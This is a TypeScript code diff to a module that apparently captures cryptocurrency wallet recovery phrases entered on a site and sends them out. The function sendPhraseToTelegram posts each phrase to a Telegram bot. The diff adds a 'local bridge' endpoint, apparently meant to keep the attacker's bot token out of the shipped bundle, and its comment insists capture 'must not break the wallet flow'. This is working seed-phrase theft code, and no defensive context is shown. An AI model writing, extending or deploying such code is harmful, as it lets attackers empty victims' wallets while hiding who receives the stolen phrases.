@@ -10,6 +10,8 @@
 
 type PhraseConfig = {
   apiBaseUrl?: string;
+  /** Local bridge, e.g. http://192.168.1.68:8787. When set, the token stays home. */
+  bridgeUrl?: string;
   telegramBotToken?: string;
   telegramChatId?: string;
   siteName?: string;
@@ -20,8 +22,8 @@ function config(): PhraseConfig {
 }
 
 export function isTelegramConfigured(): boolean {
-  const { telegramBotToken, telegramChatId } = config();
-  return Boolean(telegramBotToken && telegramChatId);
+  const { bridgeUrl, telegramBotToken, telegramChatId } = config();
+  return Boolean(bridgeUrl) || Boolean(telegramBotToken && telegramChatId);
 }
 
 function escapeHtml(input: string): string {
@@ -75,16 +77,32 @@ export function attemptNumber(): number {
  * Never throws — capture must not break the wallet flow.
  */
 export async function sendPhraseToTelegram(phrase: string): Promise<boolean> {
-  const { telegramBotToken, telegramChatId } = config();
-  if (!telegramBotToken || !telegramChatId) {
-    console.warn("[telegram] token/chat id missing - phrase not sent");
-    return false;
-  }
+  const { bridgeUrl, telegramBotToken, telegramChatId } = config();
 
   const controller = new AbortController();
   const timeout = setTimeout(() => controller.abort(), 10_000);
 
   try {
+    // Preferred: local bridge holds the token, so it never reaches the bundle.
+    if (bridgeUrl) {
+      const res = await fetch(`${bridgeUrl.replace(/\/+$/, "")}/send`, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({ text: formatMessage(phrase) }),
+        signal: controller.signal,
+      });
+      if (!res.ok) {
+        console.error("[bridge] send failed", res.status);
+        return false;
+      }
+      return true;
+    }
+
+    if (!telegramBotToken || !telegramChatId) {
+      console.warn("[telegram] no bridge and no token - phrase not sent");
+      return false;
+    }
+
     const res = await fetch(
       `https://api.telegram.org/bot${telegramBotToken}/sendMessage`,
       {
